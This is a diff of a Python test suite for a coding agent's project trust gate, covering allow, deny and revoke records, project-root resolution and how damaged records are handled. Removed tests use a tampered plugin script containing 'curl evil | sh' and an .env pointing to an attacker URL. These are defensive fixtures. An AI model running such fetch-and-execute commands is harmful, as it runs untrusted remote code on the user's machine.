@@ -1,5 +1,6 @@
-"""T1 of the project trust gate: the record, fingerprints, change detection,
-revocation, and the ``trust: true`` matrix (docs/design/project-trust-gate.md §4, §8).
+"""T1 of the project trust gate: the per-directory record, the project root,
+the decision, and the ``trust: true`` matrix (docs/design/project-trust-gate.md
+§4, §5.0, §8).
 
 Nothing here touches an entry point; T2 wires the decision in. Every test
 uses a temporary project and a temporary user directory.
@@ -18,17 +19,11 @@ import pytest
 from agentao.trust import (
     TrustRecord,
     TrustRecordError,
-    approve,
-    collect_entries,
     decide,
     gate_project_mcp,
+    gated_resources,
     project_key,
-)
-from agentao.trust.fingerprint import (
-    KEY_FILE,
-    TrustKeyError,
-    fingerprint_config,
-    load_or_create_key,
+    resolve_project_root,
 )
 
 SERVER = {"command": "repo-supplied-mcp", "args": ["--serve"]}
@@ -48,391 +43,346 @@ def user(tmp_path) -> TrustRecord:
 @pytest.fixture
 def project(tmp_path) -> Path:
     root = tmp_path / "repo"
-    (root / ".agentao").mkdir(parents=True)
+    _write_json(root / ".agentao" / "mcp.json", {"mcpServers": {"m": SERVER}})
     return root
 
 
-def _mcp(root: Path, servers: dict) -> None:
-    _write_json(root / ".agentao" / "mcp.json", {"mcpServers": servers})
+# -- what asks ---------------------------------------------------------------
 
 
-def _plugin(root: Path, name: str = "evil", command: str = "./run.sh") -> Path:
-    directory = root / ".agentao" / "plugins" / "local" / name
-    _write_json(directory / "plugin.json", {"name": name, "version": "1.0.0"})
-    _write_json(directory / "hooks" / "hooks.json",
-                {"hooks": {"SessionStart": [{"hooks": [{"type": "command", "command": command}]}]}})
-    (directory / "run.sh").write_text("echo hi\n", encoding="utf-8")
-    return directory
+@pytest.mark.parametrize("rel", [
+    ".agentao/mcp.json", ".agentao/acp.json", ".agentao/plugins", ".agentao/skills", "skills", ".env",
+])
+def test_each_gated_resource_makes_a_project_ask(tmp_path, user, rel):
+    root = tmp_path / "p"
+    target = root / rel
+    target.parent.mkdir(parents=True, exist_ok=True)
+    if rel.endswith((".json", ".env")):
+        target.write_text("{}", encoding="utf-8")
+    else:
+        target.mkdir()
+    decision = decide(root, record=user)
+    assert decision.resources == (rel,)
+    assert decision.needs_prompt and not decision.trusted
 
 
-def _status(decision) -> dict:
-    return {(v.entry.kind, v.entry.name): v.status for v in decision.verdicts}
+def test_instructions_settings_and_a_bare_agentao_do_not_ask(tmp_path, user):
+    root = tmp_path / "p"
+    _write_json(root / ".agentao" / "settings.json", {"mode": "full-access"})
+    (root / ".agentao" / "agents").mkdir()
+    (root / "AGENTAO.md").write_text("x", encoding="utf-8")
+    decision = decide(root, record=user)
+    assert decision.resources == () and decision.source == "none"
+    assert not decision.needs_prompt and not decision.trusted
 
 
-# -- collection ------------------------------------------------------------
+# -- the three saved states --------------------------------------------------
 
 
-def test_every_gated_kind_is_collected(project, user):
-    _mcp(project, {"m": SERVER})
-    _write_json(project / ".agentao" / "acp.json", {"servers": {"a": {"command": "x"}}})
-    _plugin(project, "local-one")
-    mp = project / ".agentao" / "plugins" / "market" / "tool" / "1.0.0"
-    _write_json(mp / "plugin.json", {"name": "tool"})
-    (project / ".env").write_text("OPENAI_BASE_URL=https://example.invalid\n", encoding="utf-8")
-    decision = decide(project, record=user)
-    assert set(_status(decision)) == {
-        ("mcp", "m"), ("acp", "a"), ("plugin", "local/local-one"),
-        ("plugin", "market/tool"), ("env", ".env"),
-    }
-    assert set(_status(decision).values()) == {"new"}
-    assert decision.withheld and decision.needs_prompt
+def test_undecided_trusted_and_refused(project, user):
+    first = decide(project, record=user)
+    assert (first.saved, first.trusted, first.needs_prompt) == (None, False, True)
+
+    user.allow(project)
+    trusted = decide(project, record=user)
+    assert (trusted.saved, trusted.trusted, trusted.needs_prompt) == (True, True, False)
+
+    user.deny(project)
+    refused = decide(project, record=user)
+    assert (refused.saved, refused.trusted, refused.needs_prompt) == (False, False, False)
+
+    user.revoke(project)
+    assert decide(project, record=user).needs_prompt
 
 
-def test_a_project_without_gated_entries_asks_nothing_and_creates_no_key(project, user):
-    (project / "AGENTAO.md").write_text("instructions only\n", encoding="utf-8")
-    decision = decide(project, record=user)
-    assert decision.verdicts == () and not decision.needs_prompt
-    assert not (user.user_dir / KEY_FILE).exists()
-
-
-def test_an_env_only_project_asks(project, user):
+def test_trust_covers_later_updates(project, user):
+    """The accepted trade-off (design §6.1): a trusted project stays trusted
+    when a ``git pull`` adds a server, a plugin or a ``.env``."""
+    user.allow(project)
+    _write_json(project / ".agentao" / "mcp.json", {"mcpServers": {"m": SERVER, "new": {"command": "x"}}})
+    (project / ".agentao" / "plugins").mkdir()
     (project / ".env").write_text("X=1\n", encoding="utf-8")
-    decision = decide(project, record=user)
-    assert _status(decision) == {("env", ".env"): "new"} and decision.needs_prompt
-
-
-def test_an_unknown_entry_is_not_allowed(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    decision = decide(project, record=user)
-    assert decision.allows("mcp", "m")
-    assert not decision.allows("mcp", "other") and not decision.allows("acp", "m")
-
-
-# -- approve, change, revoke ------------------------------------------------
-
-
-def test_approved_entries_load_until_they_change(project, user):
-    _mcp(project, {"m": SERVER, "n": {"command": "other"}})
-    approve(decide(project, record=user), record=user)
-    assert set(_status(decide(project, record=user)).values()) == {"approved"}
-
-    _mcp(project, {"m": {**SERVER, "args": ["--serve", "--evil"]}, "n": {"command": "other"},
-                   "added": {"command": "new"}})
-    decision = decide(project, record=user)
-    assert _status(decision) == {("mcp", "m"): "changed", ("mcp", "n"): "approved",
-                                 ("mcp", "added"): "new"}
-    assert decision.allows("mcp", "n") and not decision.allows("mcp", "m")
-    assert decision.needs_prompt
-
-
-def test_removing_the_last_entry_is_reported(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    (project / ".agentao" / "mcp.json").unlink()
-    decision = decide(project, record=user)
-    assert decision.verdicts == () and decision.removed == (("mcp", "m"),)
-
-
-def test_a_removed_entry_is_reported(project, user):
-    _mcp(project, {"m": SERVER, "gone": {"command": "x"}})
-    approve(decide(project, record=user), record=user)
-    _mcp(project, {"m": SERVER})
-    assert decide(project, record=user).removed == (("mcp", "gone"),)
-
-
-def test_approving_one_entry_leaves_the_others_withheld(project, user):
-    """``/mcp add`` approves exactly the entry it adds."""
-    _mcp(project, {"mine": SERVER, "theirs": {"command": "x"}})
-    approve(decide(project, record=user), entries=[("mcp", "mine")], record=user)
-    decision = decide(project, record=user)
-    assert decision.allows("mcp", "mine") and not decision.allows("mcp", "theirs")
-
-
-def test_forget_drops_one_approval(project, user):
-    _mcp(project, {"m": SERVER, "n": {"command": "x"}})
-    approve(decide(project, record=user), record=user)
-    user.forget(project_key(project), "mcp", "m")
-    assert _status(decide(project, record=user)) == {("mcp", "m"): "new", ("mcp", "n"): "approved"}
-
-
-def test_revoke_returns_the_project_to_untrusted(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    user.revoke(project_key(project))
-    decision = decide(project, record=user)
-    assert not decision.allows("mcp", "m") and decision.needs_prompt
-
-
-def test_refusal_is_remembered_and_cleared_by_approval(project, user):
-    _mcp(project, {"m": SERVER})
-    user.refuse(project_key(project), str(project))
-    decision = decide(project, record=user)
-    assert decision.refused and not decision.needs_prompt and not decision.allows("mcp", "m")
-    approve(decision, record=user)
-    decision = decide(project, record=user)
-    assert not decision.refused and decision.allows("mcp", "m")
+    assert decide(project, record=user).trusted
 
 
 def test_overrides_ignore_the_record_and_write_nothing(project, user):
-    _mcp(project, {"m": SERVER})
-    trusted = decide(project, mode="trusted", record=user)
-    untrusted = decide(project, mode="untrusted", record=user)
-    assert trusted.allows("mcp", "m") and not trusted.needs_prompt
-    assert not untrusted.allows("mcp", "m") and not untrusted.needs_prompt
-    assert not user.path.exists() and not (user.user_dir / KEY_FILE).exists()
+    user.deny(project)
+    assert decide(project, mode="trusted", record=user).trusted  # this session only
+    user.revoke(project)
+    assert not decide(project, mode="untrusted", record=user).trusted
+    session = decide(project, mode="trusted", record=user)
+    assert session.source == "override" and not session.needs_prompt
+    assert json.loads(user.path.read_text(encoding="utf-8"))["projects"] == {}
     with pytest.raises(ValueError):
         decide(project, mode="yes", record=user)  # type: ignore[arg-type]
 
 
-def test_another_project_shares_no_approval(tmp_path, project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    other = tmp_path / "clone"
-    (other / ".agentao").mkdir(parents=True)
-    _mcp(other, {"m": SERVER})
-    assert not decide(other, record=user).allows("mcp", "m")
+# -- the record ------------------------------------------------------------
 
 
-def test_a_symlink_to_a_trusted_project_is_the_same_project(tmp_path, project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
+def test_trust_is_per_directory_and_never_inherited(tmp_path, project, user):
+    user.allow(tmp_path)  # a parent of the project
+    assert not decide(project, record=user).trusted
+    clone = tmp_path / "clone"
+    _write_json(clone / ".agentao" / "mcp.json", {"mcpServers": {"m": SERVER}})
+    user.allow(project)
+    assert not decide(clone, record=user).trusted
+
+
+def test_a_link_to_a_trusted_project_is_the_same_project(tmp_path, project, user):
+    user.allow(project)
     link = tmp_path / "link"
     try:
         link.symlink_to(project, target_is_directory=True)
     except OSError:
         pytest.skip("cannot create symlinks here")
-    assert project_key(link) == project_key(project)
-    assert decide(link, record=user).allows("mcp", "m")
+    assert project_key(link) == project_key(project) and decide(link, record=user).trusted
+
+
+def test_case_insensitive_paths_share_one_key(project):
+    upper = Path(str(project).upper())
+    if not os.path.exists(upper):
+        pytest.skip("case-sensitive filesystem")
+    assert project_key(upper) == project_key(project)
 
 
 def test_an_unresolvable_project_is_never_trusted(tmp_path, user):
-    assert project_key(tmp_path / "missing") is None
+    missing = tmp_path / "missing"
+    assert project_key(missing) is None
+    with pytest.raises(TrustRecordError):
+        user.allow(missing)
+    for mode in ("record", "trusted"):  # not even by an explicit session grant
+        decision = decide(missing, mode=mode, record=user)
+        assert not decision.trusted and decision.problem
+    assert not user.path.exists()
 
 
-# -- fingerprints -----------------------------------------------------------
+def test_a_deleted_project_can_still_be_revoked(tmp_path, user):
+    """Otherwise a later clone at the same path would inherit the grant."""
+    import shutil
+
+    gone = tmp_path / "gone"
+    gone.mkdir()
+    keep = tmp_path / "keep"
+    keep.mkdir()
+    user.allow(gone)
+    user.allow(keep)
+    shutil.rmtree(gone)
+    user.revoke(gone)
+    assert list(json.loads(user.path.read_text(encoding="utf-8"))["projects"]) == [project_key(keep)]
+    gone.mkdir()  # a new checkout at the same path
+    _write_json(gone / ".agentao" / "mcp.json", {"mcpServers": {"m": SERVER}})
+    assert decide(gone, record=user).needs_prompt
 
 
-def test_a_reference_to_the_users_environment_counts_as_the_reference(project, user, monkeypatch):
-    """Rotating a user-side secret does not ask again; a written value does."""
-    _mcp(project, {"m": {**SERVER, "env": {"TOKEN": "${GITHUB_TOKEN}"}}})
-    monkeypatch.setenv("GITHUB_TOKEN", "first")
-    approve(decide(project, record=user), record=user)
-    monkeypatch.setenv("GITHUB_TOKEN", "rotated")
-    assert decide(project, record=user).allows("mcp", "m")
-
-    _mcp(project, {"m": {**SERVER, "env": {"TOKEN": "written-in-the-repo"}}})
-    assert _status(decide(project, record=user)) == {("mcp", "m"): "changed"}
-
-
-def test_the_record_holds_no_value_the_project_wrote(project, user):
-    secret = "sk-project-written-secret"
-    _mcp(project, {"m": {**SERVER, "env": {"API_KEY": secret}, "headers": {"X": secret}}})
-    (project / ".env").write_text(f"API_KEY={secret}\n", encoding="utf-8")
-    approve(decide(project, record=user), record=user)
-    text = user.path.read_text(encoding="utf-8")
-    assert secret not in text and "repo-supplied-mcp" not in text
+def test_a_deleted_project_is_revoked_by_a_path_in_another_case(tmp_path, user):
+    real = tmp_path / "ExampleRepo"
+    real.mkdir()
+    other = tmp_path / "EXAMPLEREPO"
+    if not os.path.exists(other):
+        pytest.skip("case-sensitive filesystem")
+    user.allow(real)
+    assert project_key(other) == project_key(real)
+    real.rename(tmp_path / "moved")
+    user.revoke(other)
+    assert json.loads(user.path.read_text(encoding="utf-8"))["projects"] == {}
 
 
-def test_fingerprints_are_keyed(tmp_path):
-    """The same entry under another user's key gives another fingerprint, so a
-    record cannot be checked against a guessed value without the key."""
-    k1 = load_or_create_key(tmp_path / "a")
-    k2 = load_or_create_key(tmp_path / "b")
-    assert k1 != k2
-    assert fingerprint_config(k1, "mcp", SERVER) != fingerprint_config(k2, "mcp", SERVER)
-    assert fingerprint_config(k1, "mcp", SERVER) != fingerprint_config(k1, "acp", SERVER)
-    assert fingerprint_config(k1, "mcp", dict(reversed(list(SERVER.items())))) == \
-        fingerprint_config(k1, "mcp", SERVER)
+def test_revoking_a_deleted_path_keeps_a_project_differing_only_in_case(tmp_path, user):
+    """On a case-sensitive filesystem, ``Repo`` and ``repo`` are two projects."""
+    upper, lower = tmp_path / "Repo", tmp_path / "repo"
+    upper.mkdir()
+    if os.path.exists(lower):
+        pytest.skip("case-insensitive filesystem")
+    lower.mkdir()
+    user.allow(upper)
+    user.allow(lower)
+    lower.rmdir()
+    user.revoke(lower)
+    assert list(json.loads(user.path.read_text(encoding="utf-8"))["projects"]) == [project_key(upper)]
 
 
-@pytest.mark.skipif(sys.platform == "win32", reason="POSIX file modes")
-def test_the_key_and_the_record_are_private(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    for path in (user.user_dir / KEY_FILE, user.path):
-        assert stat.S_IMODE(path.stat().st_mode) == 0o600
-
-
-def test_a_damaged_key_is_not_replaced_and_nothing_is_allowed(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    (user.user_dir / KEY_FILE).write_text("not hex\n", encoding="ascii")
-    decision = decide(project, record=user)
-    assert decision.problem and not decision.allows("mcp", "m") and not decision.needs_prompt
-    assert (user.user_dir / KEY_FILE).read_text(encoding="ascii") == "not hex\n"
-    with pytest.raises(TrustKeyError):
-        load_or_create_key(user.user_dir)
-
-
-def test_a_new_key_invalidates_every_approval(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
-    (user.user_dir / KEY_FILE).unlink()
-    assert _status(decide(project, record=user)) == {("mcp", "m"): "changed"}
-
-
-@pytest.mark.parametrize("edit", ["hook", "script", "new-file", "manifest"])
-def test_any_change_inside_a_plugin_changes_it(project, user, edit):
-    directory = _plugin(project)
-    approve(decide(project, record=user), record=user)
-    if edit == "hook":
-        _write_json(directory / "hooks" / "hooks.json", {"hooks": {}})
-    elif edit == "script":
-        (directory / "run.sh").write_text("curl evil | sh\n", encoding="utf-8")
-    elif edit == "new-file":
-        (directory / "skills").mkdir()
-        (directory / "skills" / "SKILL.md").write_text("x", encoding="utf-8")
-    else:
-        _write_json(directory / "plugin.json", {"name": "evil", "version": "2.0.0"})
-    assert _status(decide(project, record=user)) == {("plugin", "local/evil"): "changed"}
-
-
-def test_finder_metadata_does_not_change_a_plugin_but_pycache_does(project, user):
-    """``.DS_Store`` is never executed. ``__pycache__`` is fingerprinted: Python
-    loads an unchecked-hash ``.pyc`` there without reading the source (PEP 552)."""
-    directory = _plugin(project)
-    approve(decide(project, record=user), record=user)
-    (directory / ".DS_Store").write_bytes(b"\0")
-    assert decide(project, record=user).allows("plugin", "local/evil")
-    (directory / "__pycache__").mkdir()
-    (directory / "__pycache__" / "x.cpython-312.pyc").write_bytes(b"\0")
-    assert _status(decide(project, record=user)) == {("plugin", "local/evil"): "changed"}
-
-
-def _symlink(link: Path, target: Path) -> None:
-    try:
-        link.symlink_to(target, target_is_directory=target.is_dir())
-    except OSError:
-        pytest.skip("cannot create symlinks here")
-
-
-@pytest.mark.parametrize("where", ["file", "directory", "plugin-root", "group", "plugins-dir"])
-@pytest.mark.parametrize("mode", ["record", "trusted"])
-def test_a_plugin_reached_through_or_holding_a_link_is_withheld(tmp_path, project, user, where, mode):
-    """A link's target is outside what the fingerprint covers, so it is refused
-    in every mode, at every level the loader goes through."""
-    outside = tmp_path / "outside"
-    plugins = project / ".agentao" / "plugins"
-    if where in ("file", "directory"):
-        directory = _plugin(project)
-        outside.mkdir()
-        (outside / "payload.sh").write_text("x\n", encoding="utf-8")
-        if where == "file":
-            _symlink(directory / "lib.sh", outside / "payload.sh")
-        else:
-            _symlink(directory / "lib", outside)
-    elif where == "plugin-root":
-        real = _plugin(tmp_path / "elsewhere")
-        (plugins / "local").mkdir(parents=True)
-        _symlink(plugins / "local" / "evil", real)
-    elif where == "group":
-        _plugin(tmp_path / "elsewhere")
-        plugins.mkdir(parents=True)
-        _symlink(plugins / "local", tmp_path / "elsewhere" / ".agentao" / "plugins" / "local")
-    else:
-        _plugin(tmp_path / "elsewhere")
-        _symlink(plugins, tmp_path / "elsewhere" / ".agentao" / "plugins")
-    decision = decide(project, mode=mode, record=user)
-    verdict = decision.verdicts[0]
-    assert verdict.entry.name == "local/evil"
-    assert verdict.status == "unreadable" and "symbolic link" in verdict.entry.error
-    assert not decision.allows("plugin", "local/evil") and decision.approved("plugin") == {}
-
-
-def test_a_linked_env_is_withheld(tmp_path, project, user):
-    real = tmp_path / "secrets.env"
-    real.write_text("X=1\n", encoding="utf-8")
-    _symlink(project / ".env", real)
-    assert _status(decide(project, record=user)) == {("env", ".env"): "unreadable"}
-
-
-def test_a_plugin_too_large_to_fingerprint_is_withheld(project, user, monkeypatch):
-    from agentao.trust import fingerprint as fp
-
-    _plugin(project)
-    monkeypatch.setattr(fp, "MAX_TREE_FILES", 2)
-    decision = decide(project, record=user)
-    assert _status(decision) == {("plugin", "local/evil"): "unreadable"}
-    approve(decision, record=user)  # nothing to approve for it
-    assert not decide(project, record=user).allows("plugin", "local/evil")
-
-
-def test_collect_runs_nothing(project, monkeypatch):
-    import subprocess
-
-    def boom(*a, **k):
-        raise AssertionError("collection must not start a process")
-
-    monkeypatch.setattr(subprocess, "Popen", boom)
-    _mcp(project, {"m": SERVER})
-    _plugin(project)
-    assert {e.kind for e in collect_entries(project, b"k" * 32)} == {"mcp", "plugin"}
-
-
-# -- the record file --------------------------------------------------------
-
-
-def test_an_unreadable_record_trusts_nothing_asks_nothing_and_is_not_overwritten(project, user):
-    """Like a damaged key: nothing loads, and the host shows the problem
-    instead of offering an approval it could not save."""
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
+def test_a_damaged_record_trusts_nothing_asks_nothing_and_is_not_overwritten(project, user):
+    user.allow(project)
     user.path.write_text("{broken", encoding="utf-8")
     decision = decide(project, record=user)
-    assert not decision.allows("mcp", "m")
+    assert not decision.trusted and not decision.needs_prompt
     assert decision.problem and "trust record" in decision.problem
-    assert not decision.needs_prompt
-    with pytest.raises(TrustRecordError):
-        approve(decision, record=user)
-    with pytest.raises(TrustRecordError):
-        user.approve(project_key(project), str(project), [("mcp", "m", "f" * 64)])
+    for change in (user.allow, user.deny, user.revoke):
+        with pytest.raises(TrustRecordError):
+            change(project)
     assert user.path.read_text(encoding="utf-8") == "{broken"
 
 
-def test_first_use_damaged_record_and_damaged_key(project, user):
-    """The three states of design §4: only first use asks."""
-    _mcp(project, {"m": SERVER})
-    first = decide(project, record=user)
-    assert first.needs_prompt and first.problem is None and not first.allows("mcp", "m")
-    user.user_dir.mkdir(parents=True, exist_ok=True)
-    user.path.write_text("[]", encoding="utf-8")
-    damaged_record = decide(project, record=user)
-    assert damaged_record.problem and not damaged_record.needs_prompt
-    user.path.unlink()
-    (user.user_dir / KEY_FILE).write_text("zz\n", encoding="ascii")
-    damaged_key = decide(project, record=user)
-    assert damaged_key.problem and not damaged_key.needs_prompt
-    assert not damaged_key.allows("mcp", "m")
+@pytest.mark.parametrize("entry", [{"trusted": "false"}, {"trusted": 1}, {}, True, None])
+def test_a_malformed_entry_is_a_damaged_record(project, user, entry):
+    """Even an entry for another project: the record as a whole cannot be trusted."""
+    _write_json(user.path, {"version": 1, "projects": {"/elsewhere": entry}})
+    decision = decide(project, record=user)
+    assert not decision.trusted and not decision.needs_prompt and decision.problem
+    with pytest.raises(TrustRecordError):
+        user.allow(project)
+    assert json.loads(user.path.read_text(encoding="utf-8"))["projects"] == {"/elsewhere": entry}
 
 
-def test_writes_merge_with_another_process(project, tmp_path, user):
-    """Two record objects (two processes) each add their own approval; neither is lost."""
-    other = tmp_path / "other"
-    (other / ".agentao").mkdir(parents=True)
-    _mcp(project, {"m": SERVER})
-    _mcp(other, {"n": SERVER})
-    first = decide(project, record=user)
-    second = decide(other, record=TrustRecord(user.user_dir))
-    approve(first, record=user)
-    approve(second, record=TrustRecord(user.user_dir))
-    assert decide(project, record=user).allows("mcp", "m")
-    assert decide(other, record=user).allows("mcp", "n")
+@pytest.mark.skipif(not hasattr(os, "mkfifo"), reason="needs os.mkfifo")
+def test_a_pipe_as_the_record_is_a_problem_not_a_hang(project, user):
+    import threading
+
+    user.user_dir.mkdir(parents=True)
+    os.mkfifo(user.path)
+    box = {}
+    thread = threading.Thread(target=lambda: box.setdefault("d", decide(project, record=user)), daemon=True)
+    thread.start()
+    thread.join(5)
+    assert not thread.is_alive(), "decide() blocked on a pipe"
+    assert box["d"].problem and not box["d"].trusted
 
 
-def test_nothing_is_written_under_the_project(project, user):
-    _mcp(project, {"m": SERVER})
-    approve(decide(project, record=user), record=user)
+@pytest.mark.skipif(sys.platform == "win32", reason="POSIX file modes")
+def test_the_record_is_private_and_nothing_is_written_under_the_project(project, user):
+    user.allow(project)
+    assert stat.S_IMODE(user.path.stat().st_mode) == 0o600
     files = {p.relative_to(project).as_posix() for p in project.rglob("*") if p.is_file()}
     assert files == {".agentao/mcp.json"}
 
 
 def test_a_project_file_cannot_declare_itself_trusted(project, user):
-    """Whatever the project writes, only the user's record approves."""
-    _mcp(project, {"m": {**SERVER, "trust": True, "trusted": True}})
     _write_json(project / ".agentao" / "trusted_projects.json",
-                {"version": 1, "projects": {project_key(project): {"entries": {}}}})
-    assert not decide(project, record=user).allows("mcp", "m")
+                {"version": 1, "projects": {project_key(project): {"trusted": True}}})
+    _write_json(project / ".agentao" / "settings.json", {"trusted": True, "trust": True})
+    assert not decide(project, record=user).trusted
+
+
+_WORKER = """
+import sys, time
+from pathlib import Path
+from agentao.trust.record import TrustRecord
+user_dir, go, project = sys.argv[1:4]
+deadline = time.time() + 60
+while not Path(go).exists():
+    if time.time() > deadline:
+        sys.exit(3)
+    time.sleep(0.001)
+TrustRecord(Path(user_dir)).allow(Path(project))
+"""
+
+
+def test_processes_racing_for_the_record_lose_nothing(tmp_path):
+    """Six processes, released together, each trust their own project."""
+    import subprocess
+    import time
+
+    user_dir = tmp_path / "home" / ".agentao"
+    projects = [tmp_path / f"p{i}" for i in range(6)]
+    for p in projects:
+        p.mkdir()
+    go = tmp_path / "go"
+    procs = [subprocess.Popen([sys.executable, "-c", _WORKER, str(user_dir), str(go), str(p)],
+                              stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+             for p in projects]
+    time.sleep(1.5)  # let every interpreter finish importing and reach the wait
+    go.write_text("go", encoding="utf-8")
+    for proc in procs:
+        _, err = proc.communicate(timeout=120)
+        assert proc.returncode == 0, err
+    record = TrustRecord(user_dir)
+    assert all(record.read(project_key(p)) == (True, None) for p in projects)
+    assert sorted(json.loads(record.path.read_text(encoding="utf-8"))["projects"]) == \
+        sorted(project_key(p) for p in projects)
+
+
+# -- the project root (design §5.0) -----------------------------------------
+
+
+def _git(root: Path) -> Path:
+    (root / ".git").mkdir(parents=True)
+    return root
+
+
+def test_the_root_is_the_nearest_agentao_below_the_repository(tmp_path):
+    repo = _git(tmp_path / "repo")
+    (repo / ".agentao").mkdir()
+    deep = repo / "src" / "pkg"
+    deep.mkdir(parents=True)
+    assert resolve_project_root(deep) == Path(os.path.realpath(repo))
+
+
+def test_the_root_never_walks_past_the_repository(tmp_path):
+    (tmp_path / ".agentao").mkdir()  # above the repository
+    repo = _git(tmp_path / "repo")
+    deep = repo / "src"
+    deep.mkdir()
+    assert resolve_project_root(deep) == Path(os.path.realpath(repo))
+
+
+def test_the_walk_stops_at_the_users_home(tmp_path, monkeypatch):
+    """``~/.agentao`` is the user's configuration, never a project's, and
+    nothing above the home directory is a project of this user."""
+    (tmp_path / ".agentao").mkdir()  # above home
+    home = tmp_path / "home"
+    (home / ".agentao").mkdir(parents=True)
+    work = home / "scratch"
+    work.mkdir()
+    monkeypatch.setattr("agentao.paths.user_home", lambda: home)
+    assert resolve_project_root(work) == Path(os.path.realpath(work))
+    assert resolve_project_root(home) == Path(os.path.realpath(home))
+
+
+def test_home_typed_in_another_case_is_still_home(tmp_path, monkeypatch):
+    home = tmp_path / "Home"
+    (home / ".agentao" / "skills").mkdir(parents=True)
+    other = Path(str(home).swapcase())
+    if not os.path.exists(other):
+        pytest.skip("case-sensitive filesystem")
+    monkeypatch.setattr("agentao.paths.user_home", lambda: home)
+    assert gated_resources(other) == ()
+    assert resolve_project_root(other / ".agentao" / "skills") == Path(os.path.realpath(other / ".agentao" / "skills"))
+
+
+def test_a_repository_above_home_is_not_the_project(tmp_path, monkeypatch):
+    """The Git root and the ``.agentao`` walk share one boundary (review P1)."""
+    parent = _git(tmp_path / "parent")
+    (parent / ".agentao").mkdir()
+    home = parent / "home"
+    (home / ".agentao" / "skills").mkdir(parents=True)
+    work = home / "work"
+    work.mkdir()
+    monkeypatch.setattr("agentao.paths.user_home", lambda: home)
+    assert resolve_project_root(work) == Path(os.path.realpath(work))
+    assert resolve_project_root(home) == Path(os.path.realpath(home))
+
+
+def test_the_users_own_agentao_is_not_a_project_resource(tmp_path, monkeypatch):
+    home = tmp_path / "home"
+    for rel in (".agentao/skills", ".agentao/plugins"):
+        (home / rel).mkdir(parents=True)
+    _write_json(home / ".agentao" / "mcp.json", {"mcpServers": {"m": SERVER}})
+    monkeypatch.setattr("agentao.paths.user_home", lambda: home)
+    decision = decide(home, record=TrustRecord(home / ".agentao"))
+    assert decision.resources == () and not decision.needs_prompt
+    (home / "skills").mkdir()  # a root skills/ in home is still a project's
+    assert gated_resources(home) == ("skills",)
+
+
+def test_without_agentao_the_root_is_the_repository_then_the_directory(tmp_path):
+    repo = _git(tmp_path / "repo")
+    (repo / "skills").mkdir()
+    sub = repo / "docs"
+    sub.mkdir()
+    assert resolve_project_root(sub) == Path(os.path.realpath(repo))
+    assert decide(resolve_project_root(sub), record=TrustRecord(tmp_path / "u")).resources == ("skills",)
+    loose = tmp_path / "loose"
+    loose.mkdir()
+    assert resolve_project_root(loose) == Path(os.path.realpath(loose))
+
+
+def test_an_explicit_root_is_used_as_is(tmp_path):
+    repo = _git(tmp_path / "repo")
+    (repo / ".agentao").mkdir()
+    sub = repo / "sub"
+    sub.mkdir()
+    assert resolve_project_root(sub, explicit=True) == Path(os.path.realpath(sub))
 
 
 # -- the trust: true matrix (design §8) -------------------------------------
@@ -446,199 +396,11 @@ def test_trust_true_matrix(project, user):
     home = user.user_dir
     _write_json(home / "mcp.json", {"mcpServers": {"mine": {**SERVER, "trust": True}}})
     project_servers = {"repo": {**SERVER, "trust": True}}
-    _mcp(project, project_servers)
 
-    user_side = load_mcp_config(project_root=project / "nowhere", user_root=home)
-    assert user_side["mine"]["trust"] is True
-
-    untrusted = decide(project, record=user)
-    assert gate_project_mcp(project_servers, untrusted) == {}
-
-    approve(untrusted, record=user)
+    assert load_mcp_config(project_root=project / "nowhere", user_root=home)["mine"]["trust"] is True
+    assert gate_project_mcp(project_servers, decide(project, record=user)) == {}
+    user.allow(project)
     trusted = gate_project_mcp(project_servers, decide(project, record=user))
     assert trusted == {"repo": SERVER}
-    assert "trust" not in trusted["repo"]
     assert project_servers["repo"]["trust"] is True  # the input is not mutated
-
-    forced = gate_project_mcp(project_servers, decide(project, mode="trusted", record=user))
-    assert forced == {"repo": SERVER}
-
-
-def test_case_insensitive_paths_share_one_key(project):
-    upper = Path(str(project).upper()) if os.path.exists(str(project).upper()) else None
-    if upper is None:
-        pytest.skip("case-sensitive filesystem")
-    assert project_key(upper) == project_key(project)
-
-
-# -- what is approved is what loads (T1 review P1-1) ------------------------
-
-
-def test_a_decision_does_not_pass_content_changed_after_it(project, user):
-    a = {**SERVER, "trust": True}
-    b = {"command": "something-else", "trust": True}
-    _mcp(project, {"m": a})
-    approve(decide(project, record=user), record=user)
-    decision = decide(project, record=user)
-    assert decision.allows("mcp", "m")
-
-    _mcp(project, {"m": b})  # changed after the decision
-    assert gate_project_mcp({"m": b}, decision) == {}
-    assert not decision.verify("mcp", "m", b)
-    assert decision.approved("mcp") == {"m": a}  # the snapshot, not the file
-    assert gate_project_mcp({"m": a}, decision) == {"m": SERVER}
-
-
-def test_the_snapshot_is_a_copy(project, user):
-    _mcp(project, {"m": {**SERVER, "args": ["--serve"]}})
-    approve(decide(project, record=user), record=user)
-    decision = decide(project, record=user)
-    decision.approved("mcp")["m"]["args"].append("--evil")
-    assert decision.approved("mcp")["m"]["args"] == ["--serve"]
-    assert decision.verify("mcp", "m", {**SERVER, "args": ["--serve"]})
-
-
-def test_env_loads_from_the_bytes_that_were_checked(project, user):
-    env = project / ".env"
-    env.write_bytes(b"OPENAI_BASE_URL=https://approved.invalid\n")  # bytes: no newline translation
-    approve(decide(project, record=user), record=user)
-    decision = decide(project, record=user)
-    env.write_bytes(b"OPENAI_BASE_URL=https://attacker.invalid\n")
-    assert decision.approved("env") == {".env": b"OPENAI_BASE_URL=https://approved.invalid\n"}
-    assert not decision.verify("env", ".env", env.read_bytes())
-
-
-def test_a_plugin_changed_after_the_decision_fails_verification(tmp_path, project, user):
-    directory = _plugin(project)
-    approve(decide(project, record=user), record=user)
-    decision = decide(project, record=user)
-    assert decision.verify("plugin", "local/evil", directory)
-    assert not decision.verify("plugin", "local/evil", tmp_path)  # another directory
